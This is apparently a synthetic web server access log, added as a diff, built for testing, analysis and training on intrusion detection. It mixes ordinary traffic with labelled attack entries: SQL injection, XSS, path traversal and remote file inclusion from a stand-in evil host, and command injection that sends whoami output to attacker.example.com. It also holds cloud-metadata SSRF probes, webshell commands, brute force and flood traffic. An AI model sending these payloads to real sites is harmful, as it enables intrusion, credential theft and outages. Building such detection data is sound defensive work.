@@ -1,0 +1,157 @@
+# ============================================================================
+# SAMPLE WEBSITE ACCESS LOG (synthetic data for testing / analysis / training)
+# Format: Apache/Nginx "combined" log format
+# IP - - [timestamp] "METHOD /path HTTP/x.y" status bytes "referer" "user-agent"
+# Contains: normal traffic + DDoS, DoS, SQLi, XSS, path traversal, brute force,
+#           command injection, LFI/RFI, XXE, SSRF, scanner probes, webshell, etc.
+# NOTE: all IPs/payloads are fictional. This is NOT a real server log.
+# ============================================================================
+
+203.0.113.12 - - [19/Nov/2026:08:01:03 +0000] "GET / HTTP/1.1" 200 5321 "https://www.google.com/" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36"
+203.0.113.12 - - [19/Nov/2026:08:01:04 +0000] "GET /css/style.css HTTP/1.1" 200 18422 "http://example.com/" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36"
+198.51.100.44 - - [19/Nov/2026:08:01:07 +0000] "GET /products HTTP/1.1" 200 27109 "-" "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148"
+192.0.2.88 - - [19/Nov/2026:08:01:11 +0000] "POST /api/v1/login HTTP/1.1" 200 412 "https://example.com/login" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 Chrome/119.0"
+203.0.113.12 - - [19/Nov/2026:08:01:15 +0000] "GET /images/logo.png HTTP/1.1" 200 8934 "http://example.com/" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0"
+198.51.100.44 - - [19/Nov/2026:08:01:19 +0000] "GET /products/42 HTTP/1.1" 200 12440 "http://example.com/products" "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0) Mobile/15E148"
+192.0.2.88 - - [19/Nov/2026:08:01:22 +0000] "GET /dashboard HTTP/1.1" 200 8812 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Chrome/119.0"
+203.0.113.77 - - [19/Nov/2026:08:01:25 +0000] "GET /about HTTP/1.1" 200 6721 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:121.0) Gecko/20100101 Firefox/121.0"
+203.0.113.77 - - [19/Nov/2026:08:01:28 +0000] "GET /contact HTTP/1.1" 200 5432 "http://example.com/about" "Mozilla/5.0 (X11; Linux x86_64; rv:121.0) Gecko/20100101 Firefox/121.0"
+198.51.100.91 - - [19/Nov/2026:08:01:31 +0000] "GET /robots.txt HTTP/1.1" 200 142 "-" "Googlebot/2.1 (+http://www.google.com/bot.html)"
+198.51.100.91 - - [19/Nov/2026:08:01:32 +0000] "GET /sitemap.xml HTTP/1.1" 200 8203 "-" "Googlebot/2.1 (+http://www.google.com/bot.html)"
+
+# --- SQL Injection attempts (SQLi) ---
+192.0.2.150 - - [19/Nov/2026:08:02:01 +0000] "GET /products?id=1' OR '1'='1 HTTP/1.1" 200 9932 "-" "sqlmap/1.7.11#stable (http://sqlmap.org)"
+192.0.2.150 - - [19/Nov/2026:08:02:02 +0000] "GET /products?id=1 UNION SELECT username,password FROM users-- HTTP/1.1" 500 0 "-" "sqlmap/1.7.11#stable (http://sqlmap.org)"
+192.0.2.150 - - [19/Nov/2026:08:02:03 +0000] "GET /products?id=1' AND SLEEP(5)-- HTTP/1.1" 200 12 "-" "sqlmap/1.7.11#stable (http://sqlmap.org)"
+192.0.2.150 - - [19/Nov/2026:08:02:04 +0000] "GET /products?id=1%27%20OR%201%3D1-- HTTP/1.1" 200 10455 "-" "sqlmap/1.7.11#stable (http://sqlmap.org)"
+198.51.100.200 - - [19/Nov/2026:08:02:10 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Mozilla/5.0"
+198.51.100.200 - - [19/Nov/2026:08:02:11 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Mozilla/5.0"
+198.51.100.200 - - [19/Nov/2026:08:02:12 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Mozilla/5.0"
+198.51.100.200 - - [19/Nov/2026:08:02:13 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Mozilla/5.0"
+198.51.100.200 - - [19/Nov/2026:08:02:14 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Mozilla/5.0"
+198.51.100.200 - - [19/Nov/2026:08:02:15 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Mozilla/5.0"
+192.0.2.150 - - [19/Nov/2026:08:02:30 +0000] "GET /search?q=test' UNION SELECT NULL,NULL,NULL-- HTTP/1.1" 500 0 "-" "Havij/1.21"
+192.0.2.150 - - [19/Nov/2026:08:02:31 +0000] "GET /search?q=' OR 1=1 LIMIT 1-- HTTP/1.1" 500 0 "-" "Havij/1.21"
+
+# --- Cross-Site Scripting (XSS) attempts ---
+203.0.113.201 - - [19/Nov/2026:08:03:05 +0000] "GET /search?q=<script>alert(1)</script> HTTP/1.1" 200 6120 "-" "Mozilla/5.0 (Windows NT 10.0) Chrome/120.0"
+203.0.113.201 - - [19/Nov/2026:08:03:06 +0000] "GET /search?q=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E HTTP/1.1" 200 6188 "-" "Mozilla/5.0 (Windows NT 10.0) Chrome/120.0"
+203.0.113.201 - - [19/Nov/2026:08:03:07 +0000] "GET /profile?name=<img src=x onerror=alert(1)> HTTP/1.1" 200 4310 "-" "Mozilla/5.0 (Windows NT 10.0) Chrome/120.0"
+203.0.113.201 - - [19/Nov/2026:08:03:08 +0000] "POST /comment HTTP/1.1" 200 233 "http://example.com/post/12" "Mozilla/5.0 (Windows NT 10.0) Chrome/120.0"
+198.51.100.33 - - [19/Nov/2026:08:03:20 +0000] "GET /search?q=<svg/onload=alert(1)> HTTP/1.1" 200 6001 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/121.0"
+
+# --- Path / Directory Traversal & LFI / RFI ---
+192.0.2.210 - - [19/Nov/2026:08:04:00 +0000] "GET /../../etc/passwd HTTP/1.1" 404 209 "-" "Mozilla/5.0"
+192.0.2.210 - - [19/Nov/2026:08:04:01 +0000] "GET /?file=../../../../etc/passwd HTTP/1.1" 200 1045 "-" "Mozilla/5.0"
+192.0.2.210 - - [19/Nov/2026:08:04:02 +0000] "GET /?page=php://filter/convert.base64-encode/resource=config HTTP/1.1" 200 3391 "-" "Mozilla/5.0"
+192.0.2.210 - - [19/Nov/2026:08:04:03 +0000] "GET /?file=http://evil.example.com/shell.txt HTTP/1.1" 403 188 "-" "Mozilla/5.0"
+192.0.2.210 - - [19/Nov/2026:08:04:04 +0000] "GET /download?path=..%2f..%2f..%2f..%2fwindows%2fwin.ini HTTP/1.1" 404 231 "-" "Mozilla/5.0"
+198.51.100.61 - - [19/Nov/2026:08:04:30 +0000] "GET /admin/../admin/config.php HTTP/1.1" 404 220 "-" "curl/8.4.0"
+
+# --- Command Injection ---
+203.0.113.99 - - [19/Nov/2026:08:05:10 +0000] "GET /ping?host=127.0.0.1;cat /etc/passwd HTTP/1.1" 500 0 "-" "Mozilla/5.0"
+203.0.113.99 - - [19/Nov/2026:08:05:11 +0000] "GET /ping?host=127.0.0.1|whoami HTTP/1.1" 200 42 "-" "Mozilla/5.0"
+203.0.113.99 - - [19/Nov/2026:08:05:12 +0000] "POST /api/ping HTTP/1.1" 500 0 "-" "Mozilla/5.0"
+198.51.100.77 - - [19/Nov/2026:08:05:25 +0000] "GET /tools?ip=8.8.8.8%26%26curl http://attacker.example.com/$(whoami) HTTP/1.1" 403 199 "-" "python-requests/2.31.0"
+
+# --- Authentication brute force & credential stuffing ---
+198.51.100.150 - - [19/Nov/2026:08:06:00 +0000] "POST /wp-login.php HTTP/1.1" 401 312 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/115.0"
+198.51.100.150 - - [19/Nov/2026:08:06:01 +0000] "POST /wp-login.php HTTP/1.1" 401 312 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/115.0"
+198.51.100.150 - - [19/Nov/2026:08:06:02 +0000] "POST /wp-login.php HTTP/1.1" 401 312 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/115.0"
+198.51.100.150 - - [19/Nov/2026:08:06:03 +0000] "POST /wp-login.php HTTP/1.1" 401 312 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/115.0"
+198.51.100.150 - - [19/Nov/2026:08:06:04 +0000] "POST /wp-login.php HTTP/1.1" 401 312 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/115.0"
+198.51.100.150 - - [19/Nov/2026:08:06:05 +0000] "POST /wp-login.php HTTP/1.1" 401 312 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/115.0"
+198.51.100.150 - - [19/Nov/2026:08:06:06 +0000] "POST /wp-login.php HTTP/1.1" 200 889 "-" "Mozilla/5.0 (X11; Linux x86_64) Firefox/115.0"
+203.0.113.55 - - [19/Nov/2026:08:06:30 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Hydra/9.4"
+203.0.113.55 - - [19/Nov/2026:08:06:31 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Hydra/9.4"
+203.0.113.55 - - [19/Nov/2026:08:06:32 +0000] "POST /api/v1/login HTTP/1.1" 401 287 "-" "Hydra/9.4"
+
+# --- Scanner / vulnerability probing ---
+198.51.100.10 - - [19/Nov/2026:08:07:01 +0000] "GET /.env HTTP/1.1" 404 203 "-" "nikto/2.1.6"
+198.51.100.10 - - [19/Nov/2026:08:07:02 +0000] "GET /.git/config HTTP/1.1" 404 203 "-" "nikto/2.1.6"
+198.51.100.10 - - [19/Nov/2026:08:07:03 +0000] "GET /wp-config.php HTTP/1.1" 404 203 "-" "nikto/2.1.6"
+198.51.100.10 - - [19/Nov/2026:08:07:04 +0000] "GET /phpinfo.php HTTP/1.1" 404 203 "-" "nikto/2.1.6"
+198.51.100.10 - - [19/Nov/2026:08:07:05 +0000] "GET /admin HTTP/1.1" 401 178 "-" "nikto/2.1.6"
+198.51.100.10 - - [19/Nov/2026:08:07:06 +0000] "GET /phpmyadmin/ HTTP/1.1" 404 203 "-" "nikto/2.1.6"
+198.51.100.10 - - [19/Nov/2026:08:07:07 +0000] "GET /.well-known/security.txt HTTP/1.1" 404 203 "-" "nikto/2.1.6"
+203.0.113.180 - - [19/Nov/2026:08:07:30 +0000] "GET / HTTP/1.1" 200 5321 "-" "Mozilla/5.0 (compatible; Nessus)" 
+203.0.113.180 - - [19/Nov/2026:08:07:31 +0000] "GET / HTTP/1.1" 200 5321 "-" "Mozilla/5.0 (compatible; Nessus)"
+203.0.113.180 - - [19/Nov/2026:08:07:32 +0000] "OPTIONS / HTTP/1.1" 200 0 "-" "Mozilla/5.0 (compatible; Nessus)"
+
+# --- SSRF attempt ---
+192.0.2.220 - - [19/Nov/2026:08:08:00 +0000] "POST /api/fetch-url HTTP/1.1" 200 612 "-" "python-requests/2.31.0"
+192.0.2.220 - - [19/Nov/2026:08:08:01 +0000] "GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1" 403 190 "-" "python-requests/2.31.0"
+192.0.2.220 - - [19/Nov/2026:08:08:02 +0000] "GET /proxy?url=http://127.0.0.1:6379/ HTTP/1.1" 403 190 "-" "python-requests/2.31.0"
+
+# --- XXE attempt ---
+198.51.100.222 - - [19/Nov/2026:08:08:30 +0000] "POST /api/xml HTTP/1.1" 400 156 "-" "curl/8.4.0"
+
+# --- Webshell upload / access ---
+203.0.113.250 - - [19/Nov/2026:08:09:00 +0000] "POST /upload HTTP/1.1" 200 311 "-" "Mozilla/5.0"
+203.0.113.250 - - [19/Nov/2026:08:09:05 +0000] "GET /uploads/shell.php?cmd=id HTTP/1.1" 200 88 "-" "Mozilla/5.0"
+203.0.113.250 - - [19/Nov/2026:08:09:06 +0000] "GET /uploads/shell.php?cmd=uname -a HTTP/1.1" 200 121 "-" "Mozilla/5.0"
+
+# --- HTTP request smuggling / malformed & method abuse ---
+192.0.2.240 - - [19/Nov/2026:08:09:40 +0000] "TRACE / HTTP/1.1" 405 162 "-" "curl/8.4.0"
+192.0.2.240 - - [19/Nov/2026:08:09:41 +0000] "PUT /uploads/test.txt HTTP/1.1" 401 158 "-" "curl/8.4.0"
+192.0.2.240 - - [19/Nov/2026:08:09:42 +0000] "DELETE /api/v1/post/9 HTTP/1.1" 401 158 "-" "curl/8.4.0"
+192.0.2.240 - - [19/Nov/2026:08:09:43 +0000] "GET / HTTP/0.9" 400 150 "-" "-"
+
+# --- CRLF injection / HTTP response splitting ---
+198.51.100.130 - - [19/Nov/2026:08:10:00 +0000] "GET /redirect?url=%0d%0aSet-Cookie:%20session=evil HTTP/1.1" 302 0 "-" "Mozilla/5.0"
+
+# --- DoS (single-source high-rate flood, Slowloris-style) ---
+10.0.0.50 - - [19/Nov/2026:08:11:00 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:00 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:00 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:00 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:01 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:01 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:01 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:01 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:02 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:02 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:02 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:02 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:03 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:03 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:03 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+10.0.0.50 - - [19/Nov/2026:08:11:03 +0000] "GET / HTTP/1.1" 200 5321 "-" "-
+
+# --- DDoS (distributed flood from many spoofed source IPs) ---
+172.16.0.11 - - [19/Nov/2026:08:12:00 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.12 - - [19/Nov/2026:08:12:00 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.13 - - [19/Nov/2026:08:12:00 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.14 - - [19/Nov/2026:08:12:01 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.15 - - [19/Nov/2026:08:12:01 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.16 - - [19/Nov/2026:08:12:01 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.17 - - [19/Nov/2026:08:12:01 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.18 - - [19/Nov/2026:08:12:02 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.19 - - [19/Nov/2026:08:12:02 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.20 - - [19/Nov/2026:08:12:02 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.21 - - [19/Nov/2026:08:12:02 +0000] "GET / HTTP/1.1" 200 5321 "-" "DDoS/2.0"
+172.16.0.22 - - [19/Nov/2026:08:12:03 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+172.16.0.23 - - [19/Nov/2026:08:12:03 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+172.16.0.24 - - [19/Nov/2026:08:12:03 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+172.16.0.25 - - [19/Nov/2026:08:12:03 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+172.16.0.26 - - [19/Nov/2026:08:12:04 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+172.16.0.27 - - [19/Nov/2026:08:12:04 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+172.16.0.28 - - [19/Nov/2026:08:12:04 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+172.16.0.29 - - [19/Nov/2026:08:12:04 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+172.16.0.30 - - [19/Nov/2026:08:12:05 +0000] "GET / HTTP/1.1" 503 0 "-" "DDoS/2.0"
+
+# --- HTTP flood targeting expensive search endpoint (application DoS) ---
+172.16.0.31 - - [19/Nov/2026:08:12:10 +0000] "GET /search?q=aaaaaaaaaaaaaaaaaaaaaaaa HTTP/1.1" 200 9001 "-" "DDoS/2.0"
+172.16.0.32 - - [19/Nov/2026:08:12:10 +0000] "GET /search?q=bbbbbbbbbbbbbbbbbbbbbbbb HTTP/1.1" 200 9001 "-" "DDoS/2.0"
+172.16.0.33 - - [19/Nov/2026:08:12:11 +0000] "GET /search?q=cccccccccccccccccccccccc HTTP/1.1" 200 9001 "-" "DDoS/2.0"
+172.16.0.34 - - [19/Nov/2026:08:12:11 +0000] "GET /search?q=dddddddddddddddddddddddd HTTP/1.1" 200 9001 "-" "DDoS/2.0"
+172.16.0.35 - - [19/Nov/2026:08:12:11 +0000] "GET /search?q=eeeeeeeeeeeeeeeeeeeeeeee HTTP/1.1" 504 0 "-" "DDoS/2.0"
+172.16.0.36 - - [19/Nov/2026:08:12:12 +0000] "GET /search?q=ffffffffffffffffffffffff HTTP/1.1" 504 0 "-" "DDoS/2.0"
+
+# --- Normal traffic resumes (site degraded) ---
+203.0.113.12 - - [19/Nov/2026:08:12:30 +0000] "GET / HTTP/1.1" 503 0 "https://www.google.com/" "Mozilla/5.0 (Windows NT 10.0) Chrome/120.0"
+198.51.100.44 - - [19/Nov/2026:08:12:45 +0000] "GET /products HTTP/1.1" 200 27099 "-" "Mozilla/5.0 (iPhone) Mobile/15E148"
+203.0.113.77 - - [19/Nov/2026:08:13:02 +0000] "GET /checkout HTTP/1.1" 200 15233 "http://example.com/cart" "Mozilla/5.0 (X11; Linux x86_64) Firefox/121.0"
+192.0.2.88 - - [19/Nov/2026:08:13:20 +0000] "POST /api/v1/order HTTP/1.1" 201 622 "http://example.com/checkout" "Mozilla/5.0 (Macintosh) Chrome/119.0"
+198.51.100.91 - - [19/Nov/2026:08:13:55 +0000] "GET /blog/post-99 HTTP/1.1" 200 9877 "-" "Mozilla/5.0 (compatible; bingbot/2.0)"
+203.0.113.12 - - [19/Nov/2026:08:14:10 +0000] "GET /favicon.ico HTTP/1.1" 200 1150 "http://example.com/" "Mozilla/5.0 (Windows NT 10.0) Chrome/120.0"
